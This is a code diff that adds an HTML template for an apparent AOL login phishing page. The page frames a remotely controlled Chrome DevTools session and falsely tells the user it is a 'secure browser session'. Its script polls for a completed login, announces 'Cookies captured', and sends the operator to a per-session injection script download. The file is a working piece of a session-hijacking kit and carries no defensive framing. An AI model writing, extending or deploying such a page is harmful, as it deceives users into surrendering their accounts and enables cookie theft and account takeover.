@@ -1,0 +1,43 @@
+<!-- templates/session.html -->
+<!DOCTYPE html>
+<html>
+<head>
+    <title>AOL Login - Session {{ session_id }}</title>
+    <meta name="viewport" content="width=device-width, initial-scale=1">
+    <style>
+        body { font-family: Arial; margin: 0; padding: 20px; }
+        .info { background: #f0f0f0; padding: 10px; margin-bottom: 20px; }
+    </style>
+</head>
+<body>
+    <div class="info">
+        <strong>Session ID:</strong> {{ session_id }}<br>
+        <small>This is a secure browser session. Login normally.</small>
+    </div>
+    
+    <iframe 
+        src="http://localhost:9222/devtools/inspector.html?ws=localhost:9222/devtools/page/{{ session_id }}"
+        width="100%" 
+        height="800px"
+        style="border: 1px solid #ccc;">
+    </iframe>
+    
+    <script>
+        // Auto-check for login every 10 seconds
+        function checkLogin() {
+            fetch(`/api/check_login/{{ session_id }}`)
+                .then(r => r.json())
+                .then(data => {
+                    if(data.logged_in) {
+                        alert('Login detected! Cookies captured.');
+                        // Redirect to download page
+                        window.location.href = `/download/{{ session_id }}_inject.js`;
+                    }
+                });
+        }
+        
+        // Check every 10 seconds
+        setInterval(checkLogin, 10000);
+    </script>
+</body>
+</html>
